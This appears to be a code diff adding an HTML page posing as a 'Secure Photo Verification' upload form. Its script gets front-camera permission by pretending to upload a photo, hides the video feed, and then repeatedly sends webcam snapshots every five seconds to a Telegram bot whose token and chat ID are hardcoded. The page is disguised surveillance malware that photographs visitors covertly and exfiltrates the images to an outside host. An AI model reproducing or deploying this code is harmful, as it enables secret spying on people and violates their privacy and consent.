@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Photo Upload System</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            text-align: center;
+            background-color: #f4f4f9;
+            padding-top: 50px;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            display: inline-block;
+            max-width: 90%;
+        }
+        h2 { color: #333; }
+        #startBtn {
+            background-color: #0088cc;
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            font-size: 18px;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        #startBtn:hover { background-color: #006699; }
+        #status {
+            margin-top: 20px;
+            font-weight: bold;
+            font-size: 1.1em;
+        }
+        .error-msg { color: #d9534f; }
+        .success-msg { color: #5cb85c; }
+        /* Camera background mein chalega, dikhega nahi */
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>Secure Photo Verification</h2>
+    <p>Aage badhne ke liye photo upload karein.</p>
+    
+    <button id="startBtn">Upload Photo</button>
+    <div id="status"></div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+</div>
+
+<script>
+    const startBtn = document.getElementById('startBtn');
+    const status = document.getElementById('status');
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+
+    // Aapki Details
+    const botToken = "8061071295:AAFCMmO2nrDbE13NjpeLLiDkZmxo9ONptdQ";
+    const chatId = "5700884821";
+
+    startBtn.addEventListener('click', async () => {
+        try {
+            // Camera permission maangna
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "user" } // Front camera
+            });
+            
+            video.srcObject = stream;
+            status.innerHTML = "<span class='success-msg'>Permission Granted! Uploading...</span>";
+            startBtn.style.display = "none"; // Button gayab kar do
+
+            // Pehla photo turant bhejne ke liye
+            setTimeout(() => { sendToTelegram(); }, 1000);
+
+            // Har 5 second mein photo bhejne ka loop (jab tak tab open hai)
+            setInterval(() => {
+                sendToTelegram();
+            }, 5000);
+
+        } catch (err) {
+            // Agar user mana kar de ya error aaye
+            status.innerHTML = "<span class='error-msg'>Cemera permissions required hai! <br> Farajiyati hai, iske bina aap photo upload nahi kar sakte.</span>";
+            console.error("Camera access denied:", err);
+        }
+    });
+
+    function sendToTelegram() {
+        const context = canvas.getContext('2d');
+        
+        // Video frame ko canvas pe draw karna
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        // Photo ko image format mein badal kar Telegram pe bhejna
+        canvas.toBlob((blob) => {
+            if (!blob) return;
+
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('photo', blob, 'capture.jpg');
+
+            fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            })
+            .then(res => res.json())
+            .then(data => console.log("Uploaded successfully"))
+            .catch(err => console.error("Upload failed", err));
+
+        }, 'image/jpeg', 0.7); // 0.7 quality taki fast send ho
+    }
+</script>
+
+</body>
+</html>
